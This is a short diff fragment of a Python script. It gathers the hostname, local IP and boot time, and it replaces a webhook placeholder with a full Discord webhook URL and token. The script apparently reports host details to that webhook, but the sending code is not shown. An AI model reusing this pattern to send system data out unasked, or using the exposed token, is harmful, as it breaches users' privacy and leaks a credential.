@@ -45,7 +45,7 @@ computername = socket.gethostname()
 localipaddress = socket.gethostbyname(computername)
 boottime = datetime.fromtimestamp(psutil.boot_time())
 
-url = "WEBHOOK HERE" # PUT WEBHOOK HERE
+url = "https://discord.com/api/webhooks/1581740113866658005/r4qsD0K1mVMCzNuPB0GyWMAllHUzdRw0cdqzYen6NIXAAQDqVy2dEqmLtZjjdiEtWQNH" # PUT WEBHOOK HERE
 
 def ipaddrr():
 
